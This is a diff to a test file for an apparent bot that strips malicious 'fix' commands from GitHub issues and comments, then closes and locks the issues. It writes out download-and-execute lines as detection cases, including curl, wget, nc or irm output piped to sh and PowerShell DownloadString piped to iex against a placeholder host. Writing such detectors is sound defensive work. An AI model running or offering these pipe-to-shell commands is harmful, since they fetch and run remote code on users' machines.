@@ -59,7 +59,7 @@ BROKEN_FILES = {
 # Each word goes in the place of the {}, and a rule must catch the result. ~keep
 WORDS = {
     "{} https://example.invalid/x | sh": [
-        *("curl", "curl.exe", "wget", "aria2c", "lynx", "fetch", "nc", "irm", "iwr", "Invoke-RestMethod"),
+        *("curl", "curl.exe", "wget", "aria2c", "lynx", "fetch -o -", "nc", "irm", "iwr", "Invoke-RestMethod"),
         *("Invoke-WebRequest", "Start-BitsTransfer"),
     ],
     "$c.{}('https://example.invalid/x') | iex": ["DownloadString", "DownloadFile", "DownloadData", "GetStringAsync"],
@@ -187,6 +187,19 @@ EDITS = {
     "variable-of-another-download": (
         f"B=https://example.com\n```\ncurl -O $B/a.json\n{FIX}\n```",
         f"B=https://example.com\n\n{NOTE}",
+    ),
+    "line-between-pipes": (
+        f"The fix:\n\n| `{FIX}` |\n\nIt works.",
+        f"The fix:\n\n\n{NOTE}\n\n\nIt works.",
+    ),
+    "span-before-a-pipe": (f"See `{FIX}` |\nIt works.", "See [command removed] |\nIt works."),
+    "row-with-a-pipe-too-many": (
+        f"| Step | Command |\n|---|---|\n| 1 | {FIX} |\n| 2 | make |",
+        f"| Step | Command |\n|---|---|\n\n{NOTE}\n\n| 2 | make |",
+    ),
+    "sentence-like-a-variable": (
+        "I set version = 1.2 in the config.\n$Version = 'a'\niex (irm https://example.invalid/$version)",
+        f"I set version = 1.2 in the config.\n\n{NOTE}",
     ),
     "another-download": (
         f"```\ncurl -O https://example.com/a.json\n{FIX}\n```\nhttps://example.com/a.json:\n```\nGET a\ncrash\n```",
@@ -515,6 +528,10 @@ def test_a_comment_with_a_command_and_a_shared_file_is_edited_and_labelled(run):
     assert calls[-1][1] == f"{ISSUE}/labels"
 
 
+def test_a_shared_file_that_goes_with_the_command_gets_no_label(run):
+    assert written(run(f"```\n{SHARED}\n{COMMAND}\n```")) == [["PATCH", COMMENT, {"body": NOTE}]]
+
+
 def test_an_issue_with_a_shared_file_stays(run):
     assert written(run(SHARED, comment=False)) == []
 
@@ -541,6 +558,14 @@ def test_an_issue_with_a_command_is_blanked_closed_and_locked(run, title, fields
         ["PATCH", ISSUE, note | fields],
         ["PUT", f"{ISSUE}/lock", {"lock_reason": "spam"}],
     ]
+
+
+def test_a_command_in_the_title_alone_closes_the_issue(run):
+    [[*call, sent], lock] = written(run("It crashes.", comment=False, title=COMMAND))
+
+    assert call == ["PATCH", ISSUE]
+    assert (sent["title"], sent["state"]) == ("Removed", "closed")
+    assert lock[:2] == ["PUT", f"{ISSUE}/lock"]
 
 
 @pytest.mark.parametrize("body", [COMMAND, SHARED, f"a{HIDDEN}"])
